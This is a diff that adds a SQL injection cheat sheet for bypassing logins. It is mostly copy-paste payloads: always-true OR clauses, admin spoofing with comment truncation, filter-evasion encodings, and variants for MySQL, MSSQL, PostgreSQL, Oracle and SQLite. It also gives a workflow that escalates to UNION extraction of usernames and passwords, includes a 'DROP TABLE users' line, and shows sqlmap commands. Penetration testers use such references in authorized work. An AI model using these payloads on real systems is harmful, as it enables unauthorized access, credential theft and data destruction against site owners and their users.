@@ -1,0 +1,532 @@
+========================================
+    SQL INJECTION LOGIN BYPASS
+        Payloads & Techniques
+========================================
+
+========================================
+        HOW IT WORKS
+========================================
+
+TYPICAL LOGIN QUERY:
+    SELECT * FROM users WHERE username='INPUT' AND password='INPUT'
+
+INJECTION GOAL:
+    Manipulate the query to return true without valid credentials.
+
+INJECTED QUERY EXAMPLE:
+    SELECT * FROM users WHERE username='' OR 1=1 --' AND password='anything'
+    
+    Result: The OR 1=1 is always true, -- comments out the rest.
+    The query returns all users, and login succeeds (usually as first user).
+
+========================================
+      UNIVERSAL PAYLOADS
+      (Work on Most Databases)
+========================================
+
+-----------------------------------------
+CLASSIC OR-BASED BYPASS
+-----------------------------------------
+Standard bypass for most databases (MySQL, MSSQL, PostgreSQL, Oracle):
+
+    ' OR 1=1 --
+    ' OR 1=1 --+
+    ' OR 1=1 -- -
+
+NOTE ON COMMENTS:
+    --      Standard SQL comment (MSSQL, PostgreSQL, Oracle, MySQL)
+    --+     URL-encoded space for web requests
+    -- -    Extra dash ensures space is preserved (MySQL, PostgreSQL)
+    #       MySQL/MariaDB only
+    /*      Multi-line comment (all databases)
+
+    NOTE: MySQL and PostgreSQL require a space after --.
+    MSSQL does NOT require a space (-- alone works).
+
+-----------------------------------------
+STRING COMPARISON BYPASS
+-----------------------------------------
+Comparing string '1' to '1' (always true):
+
+    ' OR '1'='1
+    ' OR '1'='1' --
+    ' OR '1'='1' #
+    ' OR 'a'='a
+    ' OR 'x'='x' --
+
+WHY USE: Avoids integer comparison, works when input is quoted.
+
+-----------------------------------------
+EMPTY STRING LOGIC
+-----------------------------------------
+Trick logic with empty string comparison:
+
+    ' OR ''='
+    ' OR ''=''
+    ' OR ''='' --
+
+WHY USE: Sometimes bypasses basic filters looking for "1=1".
+
+-----------------------------------------
+DOUBLE QUOTE VARIANTS
+-----------------------------------------
+For backends using double-quote delimiters (rare, but exists):
+
+    " OR "1"="1
+    " OR "1"="1" --
+    " OR ""="
+
+WHY USE: Some applications use " instead of ' for string delimiters.
+
+========================================
+      USER SPOOFING PAYLOADS
+========================================
+
+-----------------------------------------
+LOGIN AS SPECIFIC USER
+-----------------------------------------
+Logs in as 'admin', ignores password check:
+
+    admin' --
+    admin' #
+    admin'--
+    admin' /*
+    admin' OR '1'='1
+    admin' OR '1'='1' --
+    admin' OR '1'='1' #
+    admin') --
+    admin') #
+
+HOW IT WORKS:
+    Query becomes: SELECT * FROM users WHERE username='admin' --' AND password='x'
+    Everything after -- is commented out, password check is ignored.
+
+OTHER USERNAMES TO TRY:
+    administrator' --
+    root' --
+    user' --
+    test' --
+    guest' --
+
+-----------------------------------------
+FIRST USER IN DATABASE
+-----------------------------------------
+Returns first row (often admin):
+
+    ' OR 1=1 --
+    ' OR 1=1 LIMIT 1 --
+    ' OR 1=1 ORDER BY id LIMIT 1 --
+
+========================================
+      DATABASE-SPECIFIC PAYLOADS
+========================================
+
+-----------------------------------------
+MySQL / MariaDB
+-----------------------------------------
+COMMENT SYNTAX: # or -- (with space) or /**/
+
+    ' OR 1=1 #
+    ' OR 1=1 --+
+    admin' #
+    admin'/*
+    ' OR '1'='1' #
+    ' OR 1=1 LIMIT 1 #
+    '-'
+    ' OR 1 #
+    ' OR 1=1 -- -
+
+SPECIAL MySQL:
+    ' OR 1=1;#
+    ' OR 1=1;--+
+    '=' 
+    '=0--+
+
+-----------------------------------------
+Microsoft SQL Server (MSSQL)
+-----------------------------------------
+COMMENT SYNTAX: -- or /**/
+
+    ' OR 1=1 --
+    ' OR 1=1 --+
+    admin' --
+    ' OR 1=1;--
+    ' OR '1'='1' --
+    
+MSSQL uses TOP instead of LIMIT, but TOP goes after SELECT
+and cannot be injected from a WHERE clause. For row limiting:
+    ' OR 1=1 ORDER BY 1 OFFSET 0 ROWS FETCH NEXT 1 ROW ONLY --  (MSSQL 2012+)
+
+NOTE: Stacked queries like '; SELECT TOP 1 ...' create a separate
+result set. The login code reads the first query, so stacked
+queries do NOT limit the original result.
+
+SPECIAL MSSQL:
+    ' OR 1=1 WAITFOR DELAY '0:0:5' --    (Time-based detection)
+
+-----------------------------------------
+PostgreSQL
+-----------------------------------------
+COMMENT SYNTAX: -- (requires trailing space)
+
+    ' OR 1=1 -- 
+    ' OR 1=1 -- -
+    ' OR 1=1 --+
+    admin' -- 
+    ' OR '1'='1' -- 
+    ' OR 1=1 LIMIT 1 -- 
+    ' OR 1=1 OFFSET 0 -- 
+
+NOTE: PostgreSQL requires a space after --. The extra dash in "-- -"
+ensures the space is visible and preserved in URL encoding.
+
+SPECIAL PostgreSQL:
+    ' OR 1=1; SELECT pg_sleep(5) --     (Time-based detection)
+    '; SELECT version() --               (Version detection)
+
+-----------------------------------------
+Oracle
+-----------------------------------------
+COMMENT SYNTAX: -- or /**/
+
+    ' OR 1=1 --
+    ' OR '1'='1' --
+    admin' --
+    ' OR 1=1 /*
+
+Oracle uses ROWNUM instead of LIMIT:
+    ' OR 1=1 AND ROWNUM=1 --
+
+SPECIAL Oracle:
+    ' OR 1=1 ORDER BY 1 --
+    ' UNION SELECT NULL FROM dual --
+
+-----------------------------------------
+SQLite
+-----------------------------------------
+COMMENT SYNTAX: -- or /**/
+
+    ' OR 1=1 --
+    ' OR 1=1 /*
+    ' OR '1'='1' --
+    admin' --
+
+SPECIAL SQLite:
+    ' OR 1=1 LIMIT 1 --
+    ' UNION SELECT sqlite_version() --
+
+========================================
+      PARENTHESIS PAYLOADS
+========================================
+
+For queries with parentheses in WHERE clause:
+
+-----------------------------------------
+SINGLE PARENTHESIS
+-----------------------------------------
+Query: WHERE (username='INPUT' AND password='INPUT')
+
+    ') OR ('1'='1
+    ') OR ('1'='1' --
+    ') OR ('1'='1' #
+    ') OR 1=1 --
+    admin') --
+    admin') #
+
+-----------------------------------------
+DOUBLE PARENTHESIS
+-----------------------------------------
+Query: WHERE ((username='INPUT') AND (password='INPUT'))
+
+    ')) OR (('1'='1
+    ')) OR 1=1 --
+    ')) OR (('1'='1' --
+    admin')) --
+
+-----------------------------------------
+MIXED/UNKNOWN STRUCTURE
+-----------------------------------------
+Try variations when parenthesis count is unknown:
+
+    ') OR '1'='1' --
+    ')) OR '1'='1' --
+    '))) OR '1'='1' --
+    ')))) OR 1=1 --
+
+========================================
+      FILTER BYPASS PAYLOADS
+========================================
+
+-----------------------------------------
+CASE VARIATION
+-----------------------------------------
+If keyword filters are case-sensitive:
+
+    ' oR 1=1 --
+    ' Or 1=1 --
+    ' OR 1=1 --
+    ' or 1=1 --
+
+-----------------------------------------
+WHITESPACE ALTERNATIVES
+-----------------------------------------
+If spaces are filtered:
+
+    '/**/OR/**/1=1/**/--
+    '%09OR%091=1%09--          (Tab character)
+    '%0aOR%0a1=1%0a--          (Newline)
+    '%0dOR%0d1=1%0d--          (Carriage return)
+    '+OR+1=1+--                (Plus sign in URL)
+
+-----------------------------------------
+KEYWORD ALTERNATIVES
+-----------------------------------------
+If OR is filtered:
+
+    ' || 1=1 --                (MySQL only - || is logical OR by default)
+    ' XOR 1=1 --               (MySQL)
+
+NOTE ON ||:
+    In MySQL (default mode), || is logical OR.
+    In Oracle and PostgreSQL, || is STRING CONCATENATION, not logical OR.
+    Do NOT use || as an OR replacement on Oracle/PostgreSQL.
+
+If = is filtered:
+    ' OR 1 LIKE 1 --
+    ' OR 1 IN (1) --
+    ' OR 1 BETWEEN 0 AND 2 --
+    ' OR 1 REGEXP 1 --         (MySQL)
+
+-----------------------------------------
+URL ENCODING
+-----------------------------------------
+Encode special characters:
+
+    %27%20OR%201%3D1%20--      (' OR 1=1 --)
+    %27%20OR%20%271%27%3D%271  (' OR '1'='1)
+
+-----------------------------------------
+DOUBLE ENCODING
+-----------------------------------------
+If application decodes twice:
+
+    %2527%2520OR%25201%253D1%2520--   (' OR 1=1 --)
+
+-----------------------------------------
+UNICODE/UTF-8 BYPASS
+-----------------------------------------
+    ＇ OR 1=1 --               (Full-width apostrophe)
+    %C0%27 OR 1=1 --           (Overlong UTF-8)
+    %EF%BC%87 OR 1=1 --        (Full-width quote)
+
+========================================
+      BOOLEAN-BASED PAYLOADS
+========================================
+
+Using boolean keywords instead of comparisons:
+
+    ' OR TRUE --               (MySQL, PostgreSQL)
+    ' OR FALSE=FALSE --
+    ' OR NOT FALSE --
+    ' OR 1 --                  (MySQL only - bare integer as boolean)
+    ' OR 'true' --             (Some ORMs)
+
+NOTE: ' OR 1 -- only works in MySQL. PostgreSQL requires explicit
+booleans (TRUE/FALSE) and rejects bare integers in boolean context.
+
+========================================
+      INTEGER INJECTION
+========================================
+
+If input field expects integer (no quotes in query):
+
+Query: WHERE id=INPUT
+
+    1 OR 1=1 --
+    1 OR 1=1 #
+    1 OR 1=1/*
+    1; DROP TABLE users --     (Dangerous! For testing only)
+
+Query: WHERE id='INPUT' (quoted integer)
+
+    1' OR '1'='1
+    1' OR 1=1 --
+    1' OR 1=1 #
+
+========================================
+      LIMIT/OFFSET PAYLOADS
+========================================
+
+Prevent multiple row errors:
+
+MySQL/PostgreSQL:
+    ' OR 1=1 LIMIT 1 --
+    ' OR 1=1 LIMIT 1 OFFSET 0 --
+    ' OR 1=1 LIMIT 0,1 --      (MySQL alternative syntax)
+
+MSSQL (2012+):
+    ' OR 1=1 ORDER BY 1 OFFSET 0 ROWS FETCH NEXT 1 ROW ONLY --
+
+    NOTE: TOP goes after SELECT and cannot be injected into a WHERE
+    clause. Stacked queries ('; SELECT TOP 1 ...') create a separate
+    result set and do NOT limit the original query's rows.
+
+Oracle:
+    ' OR 1=1 AND ROWNUM=1 --
+    ' OR 1=1 AND ROWNUM<=1 --
+
+========================================
+      NULL BYTE INJECTION
+========================================
+
+Terminate string processing:
+
+    ' OR 1=1 %00
+    admin' %00
+    ' OR '1'='1' %00
+
+WHY USE: Some parsers stop at null byte, bypassing suffix checks.
+
+========================================
+      TESTING WORKFLOW
+========================================
+
+-----------------------------------------
+STEP 1: IDENTIFY INPUT FIELDS
+-----------------------------------------
+Look for:
+    - Login forms (username, password)
+    - Search boxes
+    - URL parameters (?id=1, ?user=admin)
+    - Cookies
+    - Hidden form fields
+
+-----------------------------------------
+STEP 2: TEST FOR VULNERABILITY
+-----------------------------------------
+Enter these to trigger errors:
+
+    '
+    "
+    `
+    ')
+    ")
+    `)
+    '+(
+    ")+(
+
+Error messages confirm SQL injection is possible.
+
+-----------------------------------------
+STEP 3: DETERMINE DATABASE TYPE
+-----------------------------------------
+Based on error messages or behavior:
+
+MySQL errors:
+    "You have an error in your SQL syntax"
+    "mysql_fetch"
+
+MSSQL errors:
+    "Unclosed quotation mark"
+    "Microsoft OLE DB Provider"
+    "Microsoft SQL Server"
+    "SQLServer JDBC Driver"
+
+Microsoft Access errors:
+    "ODBC Microsoft Access Driver"
+    "Microsoft JET Database Engine"
+
+PostgreSQL errors:
+    "PSQLException"
+    "ERROR: syntax error at or near"
+
+Oracle errors:
+    "ORA-01756"
+    "Oracle error"
+    "PLS-"
+
+-----------------------------------------
+STEP 4: TRY DATABASE-SPECIFIC PAYLOADS
+-----------------------------------------
+Use payloads from appropriate section above.
+
+-----------------------------------------
+STEP 5: IDENTIFY COLUMN COUNT (for UNION)
+-----------------------------------------
+    ' ORDER BY 1 --
+    ' ORDER BY 2 --
+    ' ORDER BY 3 --
+    (Increment until error)
+
+-----------------------------------------
+STEP 6: ESCALATE TO DATA EXTRACTION
+-----------------------------------------
+Once column count known:
+
+    ' UNION SELECT NULL,NULL,NULL --
+    ' UNION SELECT 1,2,3 --
+    ' UNION SELECT username,password,NULL FROM users --
+
+========================================
+        AUTOMATION TOOLS
+========================================
+
+SQLMAP (Recommended):
+    # Test login form
+    sqlmap -u "http://target/login" --data="user=admin&pass=test" --dbs
+    
+    # Test URL parameter
+    sqlmap -u "http://target/page?id=1" --dbs
+    
+    # Specify injection point
+    sqlmap -u "http://target/login" --data="user=admin*&pass=test"
+
+BURP SUITE:
+    1. Intercept login request
+    2. Send to Intruder
+    3. Load SQLi payload list
+    4. Analyze responses
+
+========================================
+      QUICK COPY-PASTE LIST
+========================================
+
+UNIVERSAL (try these first):
+' OR 1=1 --
+' OR 1=1 #
+' OR '1'='1
+admin' --
+admin' #
+' OR 1=1 -- -
+') OR ('1'='1
+
+WITH LIMIT:
+' OR 1=1 LIMIT 1 --
+' OR 1=1 LIMIT 1 #
+
+FILTER BYPASS:
+'/**/OR/**/1=1/**/--
+' oR 1=1 --
+' OR 1 LIKE 1 --
+
+USER SPOOFING:
+admin' OR '1'='1
+admin'/*
+administrator' --
+
+PARENTHESIS:
+') OR 1=1 --
+')) OR 1=1 --
+
+========================================
+        RESOURCES
+========================================
+
+PayloadsAllTheThings:
+    https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/SQL%20Injection
+
+PortSwigger SQLi Cheat Sheet:
+    https://portswigger.net/web-security/sql-injection/cheat-sheet
+
+OWASP SQLi Guide:
+    https://owasp.org/www-community/attacks/SQL_Injection
